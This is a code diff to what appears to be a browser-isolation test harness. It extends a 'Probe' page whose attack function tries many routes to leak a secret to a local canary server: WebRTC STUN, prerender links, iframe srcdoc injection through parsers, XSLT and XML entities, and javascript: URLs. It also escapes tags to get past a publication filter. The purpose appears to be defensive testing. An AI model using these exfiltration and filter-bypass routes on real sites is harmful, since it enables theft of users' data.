@@ -19,7 +19,8 @@ export async function startCanary() {
   await Promise.all([once(server.listen(0, "127.0.0.1"), "listening"), once(udp, "listening")]);
   return {
     hits, state, http: `127.0.0.1:${server.address().port}`, stun: `127.0.0.1:${udp.address().port}`,
-    reset() { hits.length = 0; state.connections = 0; state.packets = 0; },
+    // An open connection would be used again, and a new preconnect would go unseen.
+    reset() { server.closeAllConnections(); hits.length = 0; state.connections = 0; state.packets = 0; },
     close() { server.closeAllConnections(); server.close(); udp.close(); },
   };
 }
@@ -34,10 +35,15 @@ export const LEAVING_ROUTES = [
 function attack({ http, stun, leaving, route: fixed }) {
   // Written in two parts because this function is printed inside a script element.
   const end = "</scr" + "ipt>";
-  const base = "http://" + http + "/", tried = [];
+  // Browsers do not repeat a recent prerender of the same address. No "&", which XML would refuse.
+  const base = "http://" + http + "/", nonce = Math.random(), tried = [];
+  // Routes after which the page holds an element that loads by itself or has its own window. Browsers differ in what those
+  // then send, so the protected page must never hold one.
+  const elements = [], seen = new Set(), held = "link, iframe, frame, object, embed, fencedframe";
   window.exfiltration = tried;
+  window.elements = elements;
   function run(secret, only) {
-    const to = (route) => base + route + "?d=" + encodeURIComponent(secret);
+    const to = (route) => base + route + "?d=" + encodeURIComponent(secret) + ";n=" + nonce;
     const add = (tag, props, parent = document.head) => { const node = document.createElement(tag); for (const [key, value] of Object.entries(props)) node.setAttribute(key, value); parent.append(node); return node; };
     const rtc = `(() => { const Peer = window.RTCPeerConnection || window.webkitRTCPeerConnection || window.mozRTCPeerConnection; const peer = new Peer({ iceServers: [{ urls: "stun:${stun}" }] }); peer.createDataChannel("d"); peer.createOffer().then((offer) => peer.setLocalDescription(offer)); window.keep = peer; })()`;
     const child = (route, prepare) => { const frame = document.createElement("iframe"); prepare(frame); document.body.append(frame); return frame; };
@@ -86,28 +92,50 @@ function attack({ http, stun, leaving, route: fixed }) {
         ...Object.fromEntries(["value", "nodeValue", "textContent"].map((key) => ["attribute-" + key, (frame, html) => { const node = document.createAttribute("srcdoc"); frame.setAttributeNode(node); node[key] = html; }])),
       }).map(([name, prepare]) => ["webrtc-" + name, () => child(name, (frame) => prepare(frame, "<script>" + rtc + end))])),
       ...Object.fromEntries(Object.entries({
+        "element-ns": () => document.createElementNS("http://www.w3.org/1999/xhtml", "x:link"),
+        "element-object": () => { let reads = 0; return document.createElement({ toString: () => reads++ ? "link" : "p" }); },
+        "create-document": () => document.importNode(document.implementation.createDocument("http://www.w3.org/1999/xhtml", "link", null).documentElement, true),
+        "custom-element": () => { class Link extends HTMLLinkElement {} customElements.define("x-link", Link, { extends: "link" }); return new Link(); },
+      }).map(([name, make]) => ["prerender-" + name, () => { const node = make(); node.rel = "prerender"; node.href = to("prerender-" + name); document.head.append(node); }])),
+      ...Object.fromEntries(Object.entries({
         template: (html) => { const node = document.createElement("template"); node.innerHTML = html; return node.content.cloneNode(true); },
         fragment: (html) => document.createRange().createContextualFragment(html),
         unsafe: (html) => { const node = document.createElement("div"); node.setHTMLUnsafe(html); return node; },
         shadow: (html) => { const node = document.createElement("div"); node.attachShadow({ mode: "open" }).innerHTML = html; return node; },
         outer: (html) => { const node = document.createElement("div"), inner = document.createElement("p"); node.append(inner); inner.outerHTML = html; return node; },
         command: (html) => { const node = document.createElement("div"); node.contentEditable = "true"; document.body.append(node); node.focus(); document.execCommand("insertHTML", false, html); return node; },
-        parser: (html) => document.importNode(new DOMParser().parseFromString(html, "text/html").body, true),
-        "parser-unsafe": (html) => document.importNode(Document.parseHTMLUnsafe(html).body, true),
+        parser: (html) => document.importNode(new DOMParser().parseFromString(html, "text/html").documentElement, true),
+        "parser-unsafe": (html) => document.importNode(Document.parseHTMLUnsafe(html).documentElement, true),
         document: (html) => { const other = document.implementation.createHTMLDocument(""); other.body.innerHTML = html; return document.importNode(other.body, true); },
         "xml-parser": (_, xml) => document.importNode(new DOMParser().parseFromString(xml, "application/xhtml+xml").documentElement, true),
-        "xml-entity": (_, xml) => document.importNode(new DOMParser().parseFromString(`<!DOCTYPE d [<!ENTITY x '${xml.replace("iframe", "&#105;frame").replace("srcdoc", "src&#100;oc").replaceAll("&quot;", "&#38;quot;").replaceAll("&lt;", "&#38;lt;").replaceAll("&gt;", "&#38;gt;").replaceAll("'", "&#39;")}'>]><d>&x;</d>`, "application/xml").documentElement.firstElementChild, true),
+        // The newer methods take a string or return a stream, and some put the result next to the node.
+        newer: (html) => {
+          const box = document.createElement("div");
+          for (const key of Object.getOwnPropertyNames(Element.prototype).filter((name) => /HTML/.test(name) && !/^(inner|outer|get|insertAdjacent|setHTMLUnsafe)/.test(name))) {
+            const node = document.createElement("div");
+            box.append(node);
+            try {
+              const writer = node[key](html, { sanitizer: { elements: ["link", "iframe"], attributes: ["rel", "href", "srcdoc"] } })?.getWriter?.();
+              if (writer) void writer.write(html).then(() => writer.close()).catch(() => {});
+            } catch {}
+          }
+          return box;
+        },
+        "xml-entity": (_, xml) => document.importNode(new DOMParser().parseFromString(`<!DOCTYPE d [<!ENTITY x '${xml.replace(/iframe|link/, (tag) => "&#" + tag.charCodeAt(0) + ";" + tag.slice(1)).replace("srcdoc", "src&#100;oc").replaceAll("&quot;", "&#38;quot;").replaceAll("&lt;", "&#38;lt;").replaceAll("&gt;", "&#38;gt;").replaceAll("'", "&#39;")}'>]><d>&x;</d>`, "application/xml").documentElement.firstElementChild, true),
         "xml-inner": (_, xml) => { const other = document.implementation.createDocument(null, "d"); other.documentElement.innerHTML = xml; return document.importNode(other.documentElement.firstElementChild, true); },
         xslt: (_, xml) => {
-          const sheet = new DOMParser().parseFromString(`<x:stylesheet version="1.0" xmlns:x="http://www.w3.org/1999/XSL/Transform"><x:template match="/">${xml.replace("srcdoc", "SRC").replace(/ SRC="([^"]*)"/, "><x:attribute name=\"{concat('src','doc')}\">$1</x:attribute").replace("/>", "</h:iframe>")}</x:template></x:stylesheet>`, "application/xml");
+          const sheet = new DOMParser().parseFromString(`<x:stylesheet version="1.0" xmlns:x="http://www.w3.org/1999/XSL/Transform"><x:template match="/">${xml.replace("srcdoc", "SRC").replace(/ SRC="([^"]*)"\/>/, "><x:attribute name=\"{concat('src','doc')}\">$1</x:attribute></h:iframe>")}</x:template></x:stylesheet>`, "application/xml");
           const processor = new XSLTProcessor();
           processor.importStylesheet(sheet);
           return processor.transformToFragment(document, document);
         },
-      }).map(([name, make]) => ["webrtc-" + name, () => {
+      }).flatMap(([name, make]) => [["webrtc-" + name, () => {
         const inner = ("<script>" + rtc + end).replaceAll('"', "&quot;").replaceAll("<", "&lt;").replaceAll(">", "&gt;");
         document.body.append(make(`<iframe srcdoc="${inner}"></iframe>`, `<h:iframe xmlns:h="http://www.w3.org/1999/xhtml" srcdoc="${inner}"/>`));
-      }])),
+      }], ["prerender-" + name, () => {
+        const link = `rel="prerender" href="${to("prerender-" + name)}"`;
+        document.body.append(make(`<link ${link}>`, `<h:link xmlns:h="http://www.w3.org/1999/xhtml" ${link}/>`));
+      }]])),
       "webrtc-javascript-url": () => child("webrtc-javascript-url", (frame) => { frame.src = "javascript:" + rtc; }),
       "webrtc-javascript-self": () => { location.href = "javascript:" + JSON.stringify("<script>" + rtc + end); },
       "webrtc-javascript-link": () => add("a", { href: "javascript:" + encodeURIComponent(JSON.stringify("<script>" + rtc + end)) }, document.body).click(),
@@ -139,7 +167,12 @@ function attack({ http, stun, leaving, route: fixed }) {
       const name = names.shift();
       if (!name) { document.documentElement.dataset.done = "true"; console.log("every route tried"); return; }
       try { routes[name](); tried.push(name); } catch (error) { tried.push(name + ": " + error.name); }
-      setTimeout(step, 20);
+      setTimeout(() => {
+        for (const root of [document, ...[...document.querySelectorAll("*")].flatMap((node) => node.shadowRoot ?? [])]) for (const node of root.querySelectorAll(held)) {
+          if (!seen.has(node)) { seen.add(node); elements.push(name); }
+        }
+        step();
+      }, 20);
     };
     step();
   }
@@ -149,5 +182,7 @@ function attack({ http, stun, leaving, route: fixed }) {
 
 /** `route` runs only that one. */
 export function exfiltrationPage(canary, route) {
-  return `<!doctype html><html lang="en"><head><title>Probe</title></head><body><p>Probe</p><script>(${attack})(${JSON.stringify({ http: canary.http, stun: canary.stun, leaving: LEAVING_ROUTES, route })})</script></body></html>`;
+  // Publication refuses these tags in script text. An attacker writes them another way, so this page does too.
+  const script = String(attack).replace(/<(?=(?:h:)?(?:link|iframe)[\s>])/g, "\\x3c");
+  return `<!doctype html><html lang="en"><head><title>Probe</title></head><body><p>Probe</p><script>(${script})(${JSON.stringify({ http: canary.http, stun: canary.stun, leaving: LEAVING_ROUTES, route })})</script></body></html>`;
 }
